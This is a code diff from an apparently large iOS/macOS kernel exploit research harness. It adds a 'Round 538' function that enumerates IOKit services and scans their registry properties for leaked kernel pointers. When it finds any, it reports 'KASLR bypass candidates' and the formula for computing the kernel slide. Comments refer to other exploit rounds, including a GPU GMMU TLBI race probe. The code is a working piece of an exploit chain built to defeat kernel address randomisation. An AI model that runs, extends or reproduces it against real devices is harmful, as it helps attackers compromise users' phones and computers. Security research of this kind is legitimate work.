@@ -35695,6 +35695,156 @@ static void r537_shading_type7_variant(void) {
 }
 
 /* ===================================================================
+ * Round 538: IOKit Property KASLR Scan
+ *
+ * Enumerate IOKit registry properties from accessible services and
+ * scan all numeric values for kernel pointer range addresses.
+ * Historical CVEs have shown IOKit properties leaking kernel pointers.
+ * No kernel R/W needed — runs entirely in userspace via IOKit API.
+ * =================================================================== */
+
+static void r538_iokit_kaslr_scan(void) {
+    rlog("=== Round 538: IOKit Property KASLR Scan ===\n");
+    rlog("Goal: Find kernel pointer leaks in IOKit registry properties\n\n");
+
+    typedef mach_port_t io_service_t;
+    typedef mach_port_t io_connect_t;
+    typedef mach_port_t io_iterator_t;
+    typedef mach_port_t io_object_t;
+    typedef mach_port_t io_registry_entry_t;
+
+    CFMutableDictionaryRef (*p_IOServiceMatching)(const char *) =
+        (CFMutableDictionaryRef(*)(const char *))dlsym(RTLD_DEFAULT, "IOServiceMatching");
+    kern_return_t (*p_IOServiceGetMatchingServices)(mach_port_t, CFDictionaryRef, io_iterator_t *) =
+        (kern_return_t(*)(mach_port_t, CFDictionaryRef, io_iterator_t *))dlsym(RTLD_DEFAULT, "IOServiceGetMatchingServices");
+    io_object_t (*p_IOIteratorNext)(io_iterator_t) =
+        (io_object_t(*)(io_iterator_t))dlsym(RTLD_DEFAULT, "IOIteratorNext");
+    kern_return_t (*p_IORegistryEntryGetName)(io_registry_entry_t, char *) =
+        (kern_return_t(*)(io_registry_entry_t, char *))dlsym(RTLD_DEFAULT, "IORegistryEntryGetName");
+    kern_return_t (*p_IORegistryEntryCreateCFProperties)(io_registry_entry_t, CFMutableDictionaryRef *, CFAllocatorRef, uint32_t) =
+        (kern_return_t(*)(io_registry_entry_t, CFMutableDictionaryRef *, CFAllocatorRef, uint32_t))dlsym(RTLD_DEFAULT, "IORegistryEntryCreateCFProperties");
+    kern_return_t (*p_IOObjectRelease)(io_object_t) =
+        (kern_return_t(*)(io_object_t))dlsym(RTLD_DEFAULT, "IOObjectRelease");
+
+    if (!p_IOServiceMatching || !p_IOServiceGetMatchingServices ||
+        !p_IORegistryEntryCreateCFProperties || !p_IOObjectRelease ||
+        !p_IOIteratorNext || !p_IORegistryEntryGetName) {
+        rlog("  FAILED: IOKit symbol resolution\n");
+        rlog("\n=== Round 538 complete ===\n");
+        return;
+    }
+
+    const char *services[] = {
+        "IOSurfaceRoot", "AGXAccelerator", "AGXDevice",
+        "AppleAVE2Driver", "AppleKeyStore", "IOHIDSystem",
+        "AppleSPU", "AppleARMPMU", "AppleARMIODevice",
+        "IOPlatformExpertDevice", "AppleImage4",
+        "IOGraphicsAccelerator2", "AppleT8122PMGR",
+        "IOTimerEventSource", "AppleMobileFileIntegrity",
+        "IOHIDEventService", "AppleCredentialManager",
+        NULL
+    };
+
+    int total_hits = 0, services_found = 0;
+
+    for (int si = 0; services[si]; si++) {
+        CFMutableDictionaryRef matching = p_IOServiceMatching(services[si]);
+        if (!matching) continue;
+
+        io_iterator_t iter = 0;
+        kern_return_t kr = p_IOServiceGetMatchingServices(0, matching, &iter);
+        if (kr != KERN_SUCCESS || !iter) continue;
+
+        io_object_t entry;
+        int inst = 0;
+        while ((entry = p_IOIteratorNext(iter)) != 0 && inst < 2) {
+            inst++;
+            char name[128] = {0};
+            p_IORegistryEntryGetName(entry, name);
+
+            CFMutableDictionaryRef props = NULL;
+            kr = p_IORegistryEntryCreateCFProperties(entry, &props, kCFAllocatorDefault, 0);
+            if (kr != KERN_SUCCESS || !props) {
+                rlog("  [%s/%s] FAILED (kr=%#x)\n", services[si], name, kr);
+                p_IOObjectRelease(entry);
+                continue;
+            }
+
+            services_found++;
+            CFIndex nkeys = CFDictionaryGetCount(props);
+            rlog("  [%s/%s] %ld props", services[si], name, (long)nkeys);
+
+            if (nkeys > 0 && nkeys < 500) {
+                const void **keys = (const void **)malloc(sizeof(void *) * nkeys);
+                const void **vals = (const void **)malloc(sizeof(void *) * nkeys);
+                CFDictionaryGetKeysAndValues(props, keys, vals);
+                int svc_hits = 0;
+
+                for (CFIndex k = 0; k < nkeys; k++) {
+                    CFTypeRef val = vals[k];
+                    CFTypeID tid = CFGetTypeID(val);
+
+                    if (tid == CFNumberGetTypeID()) {
+                        int64_t num = 0;
+                        CFNumberGetValue((CFNumberRef)val, kCFNumberSInt64Type, &num);
+                        uint64_t unum = (uint64_t)num;
+                        if (unum >= 0xFFFFFF8000000000ULL && unum <= 0xFFFFFFFBFFFFFFFFULL) {
+                            char ks[256] = {0};
+                            if (CFGetTypeID(keys[k]) == CFStringGetTypeID())
+                                CFStringGetCString((CFStringRef)keys[k], ks, sizeof(ks), kCFStringEncodingUTF8);
+                            rlog("\n    *** KPTR: %s = 0x%llx ***", ks, (unsigned long long)unum);
+                            svc_hits++;
+                        }
+                    } else if (tid == CFDataGetTypeID()) {
+                        CFDataRef data = (CFDataRef)val;
+                        CFIndex len = CFDataGetLength(data);
+                        const uint8_t *bytes = CFDataGetBytePtr(data);
+                        for (CFIndex off = 0; off + 8 <= len; off += 4) {
+                            uint64_t v = 0;
+                            memcpy(&v, bytes + off, 8);
+                            if (v >= 0xFFFFFF8000000000ULL && v <= 0xFFFFFFFBFFFFFFFFULL) {
+                                char ks[256] = {0};
+                                if (CFGetTypeID(keys[k]) == CFStringGetTypeID())
+                                    CFStringGetCString((CFStringRef)keys[k], ks, sizeof(ks), kCFStringEncodingUTF8);
+                                rlog("\n    *** KPTR IN DATA: %s[%ld] = 0x%llx ***",
+                                     ks, (long)off, (unsigned long long)v);
+                                svc_hits++;
+                                if (svc_hits >= 5) break;
+                            }
+                        }
+                    }
+                    if (svc_hits >= 5) break;
+                }
+
+                total_hits += svc_hits;
+                rlog(svc_hits ? "\n" : " (clean)\n");
+                free(keys);
+                free(vals);
+            } else {
+                rlog(" (skipped — count out of range)\n");
+            }
+
+            CFRelease(props);
+            p_IOObjectRelease(entry);
+        }
+        if (iter) p_IOObjectRelease(iter);
+    }
+
+    rlog("\n--- Summary ---\n");
+    rlog("Services with properties: %d\n", services_found);
+    rlog("Kernel pointer hits: %d\n", total_hits);
+    if (total_hits > 0) {
+        rlog("*** KASLR BYPASS CANDIDATES FOUND ***\n");
+        rlog("slide = leaked_ptr - symbol_offset_from_kernelcache\n");
+    } else {
+        rlog("No kernel pointers in IOKit properties.\n");
+        rlog("Try: round 517 (vm_region), round 532 (sysctl), round 539 (GPU GMMU)\n");
+    }
+
+    rlog("\n=== Round 538 complete ===\n");
+}
+
+/* ===================================================================
  * Round 539: GPU GMMU TLBI Race Window Probe
  *
  * Based on IvanIVGrozny's SPTM research: iOS 27.1 ships SPTM-820.40.18
@@ -107318,6 +107468,12 @@ new_modes:
             rlog("*** rounds=539: GPU GMMU TLBI race window probe ***\n\n");
             fflush(stdout);
             r539_gpu_gmmu_probe();
+            goto done;
+        }
+        if (rounds == 538) {
+            rlog("*** rounds=538: IOKit property KASLR scan ***\n\n");
+            fflush(stdout);
+            r538_iokit_kaslr_scan();
             goto done;
         }
         if (rounds == 537) {
